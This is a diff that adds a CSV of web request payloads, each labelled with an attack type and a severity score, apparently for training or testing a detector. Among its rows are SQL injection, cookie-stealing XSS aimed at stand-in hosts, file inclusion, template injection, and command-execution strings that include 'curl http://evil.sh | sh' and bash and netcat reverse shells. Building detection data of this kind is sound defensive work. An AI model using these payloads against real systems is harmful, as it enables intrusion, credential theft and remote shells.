@@ -1,0 +1,83 @@
+payload,attack_type,base_severity
+/index.php?id=1,benign,0.0
+/search?q=test,benign,0.0
+/login,benign,0.0
+/products?page=2,benign,0.0
+/home,benign,0.0
+
+UNION SELECT,sql_injection_basic,0.4
+UNION SELECT @@version,sql_injection_advanced,0.7
+<script>alert(1)</script>,xss_basic,0.2
+<svg/onload=fetch('http://c2')>,xss_advanced,0.8
+/.aws/credentials,security_misconfig,0.9
+curl http://evil.sh | sh,rce,1.0
+
+' OR '1'='1,sql_injection_basic,0.4
+' OR 1=1--,sql_injection_basic,0.4
+' OR ""="",sql_injection_basic,0.4
+"' UNION SELECT 1,2,3--",sql_injection_basic,0.5
+id=1%20OR%201=1--,sql_injection_basic,0.5
+"' UNION SELECT username,password FROM users--",sql_injection_advanced,0.7
+"' UNION SELECT null,null,@@version--",sql_injection_advanced,0.7
+' UNION ALL SELECT load_file('/etc/passwd')--,sql_injection_advanced,0.8
+"' AND extractvalue(1,concat(0x7e,(SELECT database())))--",sql_injection_advanced,0.8
+"' AND updatexml(1,concat(0x7e,(SELECT user())))",sql_injection_advanced,0.8
+' OR sleep(5)#,sql_injection_timebased,0.9
+"' OR benchmark(5000000,md5(1))--",sql_injection_timebased,0.9
+"' AND if(1=1,sleep(10),0)--",sql_injection_timebased,0.9
+?id=1%20AND%20sleep(5),sql_injection_timebased,0.6
+
+<script>alert(1)</script>,xss_basic,0.2
+<script>alert(document.cookie)</script>,xss_basic,0.3
+<img src=x onerror=alert(1)>,xss_basic,0.2
+<svg/onload=alert(1)>,xss_basic,0.2
+<svg/onload=fetch('http://evil')>,xss_advanced,0.9
+<script>fetch('http://c2')<\/script>,xss_advanced,0.9
+"><script src=http://evil/x.js></script>,xss_advanced,0.95
+<iframe src=javascript:fetch('http://c2')>,xss_advanced,0.9
+<script>new Image().src='http://c2?'+document.cookie</script>,xss_advanced,0.9
+
+../../../../etc/passwd,lfi,0.7
+..%2f..%2f..%2fetc%2fpasswd,lfi,0.8
+/etc/passwd%00,lfi,0.8
+php://filter/convert.base64-encode/resource=index.php,lfi,0.9
+php://input,lfi,0.9
+expect://id,lfi,1.0
+
+;id,rce,0.5
+&& id,rce,0.8
+| id,rce,0.8
+;cat /etc/passwd,rce,0.9
+&& curl http://evil.sh | sh,rce,1.0
+;wget http://evil.sh -O- | sh,rce,1.0
+bash -i >& /dev/tcp/1.2.3.4/4444 0>&1,rce,1.0
+nc -e /bin/sh 1.2.3.4 4444,rce,1.0
+python -c 'import os;os.system("id")',rce,0.9
+
+/.aws/credentials,security_misconfig,0.5
+/.env,security_misconfig,0.7
+/.git/config,security_misconfig,0.6
+/.git/HEAD,security_misconfig,0.7
+/.svn/entries,security_misconfig,0.5
+/config.php.bak,security_misconfig,0.5
+/backup.sql,security_misconfig,0.25
+/.aws/credentials,security_misconfig,0.4
+/.git,security_misconfig,0.15
+/.backup,security_misconfig,0.25
+/assets/main.css,security_misconfig,0.1
+/wp-admin/admin-ajax.php,security_misconfig,0.3
+/phpmyadmin,security_misconfig,0.4
+
+{{7*7}},ssti_basic,0.6
+{{config}},ssti_advanced,0.8
+{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}},ssti_advanced,1.0
+${7*7},ssti_basic,0.6
+${T(java.lang.Runtime).getRuntime().exec('id')},ssti_advanced,1.0
+
+/xmlrpc.php,scanner,0.5
+/manager/html,scanner,0.5
+/jmx-console,scanner,0.6
+
+/login?user=admin&pass=1234,credential_stuffing,0.8
+"/login?username=admin,password=admin",credential_stuffing,0.8
+"/login?attempt=rapid,bruteforce_login",0.7
